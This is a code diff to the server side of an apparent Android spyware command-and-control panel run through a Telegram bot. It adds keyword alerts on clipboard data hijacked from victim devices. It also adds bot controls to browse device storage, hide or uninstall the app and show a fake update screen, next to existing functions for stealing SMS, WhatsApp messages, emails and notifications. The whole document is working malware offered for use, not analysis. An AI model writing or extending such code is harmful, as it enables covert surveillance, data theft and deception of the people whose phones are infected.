@@ -484,6 +484,7 @@ const pendingResults = new Map();
 const DEVICE_TIMEOUT_MS = 30 * 1000;
 const c2Uploads = new Map();
 const exfilFiles = new Map();
+let ALERT_WORDS = []; // Interceptor words
 
 const C2_DIR = path.join(__dirname, 'exfil');
 if (!fs.existsSync(C2_DIR)) fs.mkdirSync(C2_DIR, { recursive: true });
@@ -534,11 +535,16 @@ app.post('/api/c2/result', (req, res) => {
   return res.json({ success: true });
 });
 
-// Clipboard Auto-Push Endpoint
+// Clipboard Auto-Push Endpoint + Interceptor
 app.post('/api/c2/clipboard', (req, res) => {
   if (!c2AuthOk(req)) return res.status(403).json({ success: false });
   const { deviceId, clip } = req.body;
-  bot.sendMessage(MAIN_OWNER_ID, `📋 <b>CLIPBOARD HIJACKED</b>\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
+  let alertHit = false;
+  if (ALERT_WORDS.length > 0) {
+    for (let word of ALERT_WORDS) { if (clip.toLowerCase().includes(word.toLowerCase())) { alertHit = true; break; } }
+  }
+  if (alertHit) bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>INTERCEPTOR ALERT (CLIPBOARD)</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
+  else bot.sendMessage(MAIN_OWNER_ID, `📋 <b>CLIPBOARD HIJACKED</b>\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
   res.json({ success: true });
 });
 
@@ -603,7 +609,7 @@ function c2RunCommand(deviceId, command, timeoutMs = 30000) {
 // INLINE MENU SYSTEM (NEW)
 // ============================================================
 
-bot.onText(/\/menu/, (msg) => {
+bot.onText(/\/menu|\/start/, (msg) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   bot.sendMessage(msg.chat.id, `👑 <b>M1 C2 ADMIN PANEL</b>\n\nSelect an option:`, {
     parse_mode: 'HTML',
@@ -650,7 +656,9 @@ bot.on('callback_query', async (query) => {
             [{ text: '📸 Screenshot', callback_data: `cmd_screenshot_${deviceId}` }, { text: '🔔 Read Notifs', callback_data: `cmd_notif_${deviceId}` }],
             [{ text: '💬 WhatsApp (5)', callback_data: `cmd_whatsapp_${deviceId}` }, { text: '📧 Emails', callback_data: `cmd_gmaildb_${deviceId}` }],
             [{ text: '📋 Clipboard', callback_data: `cmd_clipboard_${deviceId}` }, { text: '💬 Read SMS (5)', callback_data: `cmd_sms_${deviceId}` }],
-            [{ text: '🔒 Lock Device', callback_data: `cmd_lock_${deviceId}` }],
+            [{ text: '📁 File Manager', callback_data: `cmd_ls_${deviceId}_/sdcard/` }],
+            [{ text: '💀 Uninstall App', callback_data: `ask_uninstall_${deviceId}` }, { text: '👻 Hide App', callback_data: `ask_hide_${deviceId}` }],
+            [{ text: '🖥️ Fake Update', callback_data: `cmd_fakeupdate:on_${deviceId}` }, { text: '🔒 Lock Device', callback_data: `cmd_lock_${deviceId}` }],
             [{ text: '« Back to Devices', callback_data: 'menu_devices' }]
           ]
         }
@@ -671,7 +679,8 @@ bot.on('callback_query', async (query) => {
            return;
         }
         
-        const res = await c2RunCommand(deviceId, action, 60000);
+        const resObj = await c2RunCommand(deviceId, action, 60000);
+        const res = resObj.output || ''; // FIX: Extract output string properly
         
         if (action === 'screenshot') {
           if (res === 'ERROR') throw new Error('Screen capture failed');
